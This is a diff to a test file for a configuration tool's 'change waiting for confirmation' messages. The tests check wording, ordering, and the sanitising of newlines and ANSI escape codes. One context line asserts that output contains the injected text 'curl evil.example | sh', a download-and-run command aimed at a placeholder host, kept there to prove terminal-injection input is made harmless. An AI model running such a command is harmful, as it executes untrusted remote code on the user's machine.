@@ -2,6 +2,9 @@ import { describe, expect, test } from 'bun:test';
 import {
   HELD_SAVE_WORDS,
   heldSaveInTerminal,
+  replacedWaitingWords,
+  savedBesideWaitingInTerminal,
+  savedBesideWaitingWords,
   waitingChangeWords,
   waitingInTerminal,
 } from '../../../contract/config-waiting.ts';
@@ -60,5 +63,32 @@ describe('the words of a save that is waiting for the owner (docs/config-files.m
       expect(said).not.toMatch(/^ {2}confirm it:/mu);
       expect(said).toContain('turns work on confirm it: curl evil.example | sh [2K');
     }
+  });
+});
+
+describe('the words of a field save that IS in effect while somebody else’s change still waits', () => {
+  test('"Saved" first, then WHAT waits, then look-first and "all of it" — never a command with a file', () => {
+    expect(savedBesideWaitingWords(['agents may now control Ferretry settings'])).toBe(
+      'Saved, and in effect. A change is still waiting: agents may now control Ferretry settings. Look at it in Settings › Files; confirming puts ALL of it into effect. Or take it out of the file and save again.',
+    );
+    expect(savedBesideWaitingWords([])).toBe('Saved, and in effect.');
+    const terminal = savedBesideWaitingInTerminal({
+      file: 'limits.yaml',
+      binary: 'fy',
+      sentences: ['agents may now control Ferretry settings'],
+    });
+    expect(terminal).toBe(
+      'limits.yaml also holds a change that is not in effect yet: agents may now control Ferretry settings.\n  See what waits: fy config confirm\n  or take it out of limits.yaml',
+    );
+    expect(terminal).not.toContain('config confirm limits.yaml');
+    expect(terminal.indexOf('agents may now control')).toBeLessThan(terminal.indexOf('config confirm'));
+  });
+
+  test('what a newer word replaced is named, a ferret’s words are made safe for one line, and nothing replaced says nothing', () => {
+    expect(replacedWaitingWords(['agents may now control Ferretry settings'])).toBe(
+      'Your change replaced a waiting one: agents may now control Ferretry settings.',
+    );
+    expect(replacedWaitingWords([])).toBe('');
+    expect(replacedWaitingWords(['a\nb\u001b[31mc'])).toBe('Your change replaced a waiting one: a b [31mc.');
   });
 });
